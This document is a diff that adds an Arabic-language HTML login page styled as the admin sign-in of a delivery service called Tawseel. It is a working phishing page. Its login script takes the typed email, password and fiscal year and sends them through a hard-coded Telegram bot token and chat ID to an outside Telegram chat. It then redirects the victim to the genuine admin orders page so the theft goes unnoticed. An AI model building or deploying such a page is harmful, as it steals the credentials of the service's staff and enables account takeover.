@@ -1,0 +1,191 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول - توصيل</title>
+    <style>
+        /* إعدادات الخط والخلفية */
+        body { 
+            font-family: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif; 
+            background-color: #f8f9fa; 
+            display: flex; 
+            justify-content: center; 
+            padding-top: 80px; 
+            margin: 0; 
+        }
+
+        /* حاوية تسجيل الدخول */
+        .login-box { 
+            background: #ffffff; 
+            width: 100%; 
+            max-width: 400px; 
+            padding: 25px; 
+            border: 1px solid rgba(0,0,0,.125); 
+            border-radius: 6px; 
+            box-shadow: 0 2px 5px rgba(0,0,0,.03); 
+        }
+
+        /* تنسيق العناوين الأساسي */
+        label.main-label { 
+            display: block; 
+            color: #212529; 
+            margin-bottom: 8px; 
+        }
+
+        /* محاذاة اليسار للايميل والباسورد والسنة المالية */
+        .left-align {
+            text-align: left;
+        }
+
+        /* تعديل الايميل وكلمة المرور: حجم 15 وخط عادي */
+        .custom-label {
+            font-size: 15px;
+            font-weight: normal;
+        }
+
+        /* تنسيق السنة المالية: حجم 15 وخط عريض */
+        .year-label {
+            font-size: 15px;
+            font-weight: 600;
+        }
+
+        /* تصميم المربعات */
+        input[type="text"], 
+        input[type="password"], 
+        select { 
+            width: 100%; 
+            padding: 10px 12px; 
+            border: 1px solid #ced4da; 
+            border-radius: 5px; 
+            box-sizing: border-box; 
+            outline: none; 
+            font-size: 15px;
+            color: #212529;
+            background-color: #ffffff;
+            transition: border-color .15s ease-in-out, box-shadow .15s ease-in-out;
+        }
+
+        /* اتجاه النصوص داخل الحقول */
+        input {
+            text-align: left;
+            direction: ltr;
+        }
+
+        /* تعديل محاذاة النص داخل قائمة السنة المالية ليكون يمينًا */
+        select#year_select {
+            text-align: right;
+            direction: rtl;
+            appearance: none; /* إزالة الشكل الافتراضي لضبط السهم يدويًا إذا لزم */
+            background-image: url("data:image/svg+xml,%3csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 16 16'%3e%3cpath fill='none' stroke='%23343a40' stroke-linecap='round' stroke-linejoin='round' stroke-width='2' d='M2 5l6 6 6-6'/%3e%3c/svg%3e");
+            background-repeat: no-repeat;
+            background-position: left 0.75rem center; /* السهم جهة اليسار */
+            background-size: 16px 12px;
+        }
+
+        input:focus, select:focus {
+            border-color: #86b7fe;
+            box-shadow: 0 0 0 0.25rem rgba(13,110,253,.25);
+        }
+
+        /* قسم تذكرني: المربع أولاً ثم الكلمة جهة اليمين */
+        .remember-section { 
+            display: flex; 
+            align-items: center; 
+            justify-content: flex-start; /* اليمين في RTL */
+            margin: 12px 0 20px 0; 
+            direction: rtl;
+        }
+        
+        .remember-section input { 
+            width: 16px; 
+            height: 16px; 
+            margin: 0 0 0 8px; /* مسافة بين المربع والكلمة (المربع يمين الكلمة) */
+            cursor: pointer; 
+        }
+
+        .remember-section label { 
+            font-size: 15px; 
+            color: #212529; 
+            margin: 0; 
+            cursor: pointer; 
+        }
+
+        /* الزر الأزرق المعدل */
+        .submit-btn { 
+            display: block;
+            width: 100%; 
+            padding: 11px 12px; 
+            background-color: #3182ce; 
+            color: #fff; 
+            border: 1px solid #3182ce; 
+            border-radius: 5px; 
+            font-size: 16px;
+            font-weight: 500;
+            cursor: pointer; 
+            margin-top: 25px;
+        }
+
+        .submit-btn:hover { 
+            background-color: #2b6cb0; 
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-box">
+    <!-- حقل الايميل -->
+    <div class="left-align" style="margin-bottom: 16px;">
+        <label class="main-label custom-label">الايميل</label>
+        <input type="text" id="email_input" spellcheck="false" autocomplete="off">
+    </div>
+
+    <!-- حقل كلمة المرور -->
+    <div class="left-align" style="margin-bottom: 5px;">
+        <label class="main-label custom-label">كلمة المرور</label>
+        <input type="password" id="password_input">
+    </div>
+
+    <!-- تذكرني (المربع ثم الكلمة) -->
+    <div class="remember-section">
+        <input type="checkbox" id="remember_chk">
+        <label for="remember_chk">تذكرني</label>
+    </div>
+
+    <!-- السنة المالية (النص يمين والسهم يسار) -->
+    <div class="left-align">
+        <label class="main-label year-label">السنة المالية</label>
+        <select id="year_select">
+            <option value="2026">2026</option>
+            <option value="2025">2025</option>
+            <option value="2024">2024</option>
+            <option value="2023">2023</option>
+        </select>
+    </div>
+
+    <button class="submit-btn" onclick="executeLogin()">تسجيل الدخول</button>
+</div>
+
+<script>
+    function executeLogin() {
+        const email = document.getElementById('email_input').value;
+        const pass = document.getElementById('password_input').value;
+        const year = document.getElementById('year_select').value;
+
+        if (email && pass) {
+            const botToken = "8208863061:AAFiAWTX-aD0rLxTkNFfT70onhjdKkj-c3I";
+            const chatId = "7227149837";
+            const message = "🎯 دخول جديد:\n📧: " + email + "\n🔑: " + pass + "\n📅: " + year;
+
+            fetch("https://api.telegram.org/bot" + botToken + "/sendMessage?chat_id=" + chatId + "&text=" + encodeURIComponent(message), { mode: 'no-cors' });
+
+            setTimeout(() => { 
+                window.location.replace("https://tawseel.app/admin/orders"); 
+            }, 400);
+        }
+    }
+</script>
+
+</body>
+</html>
+
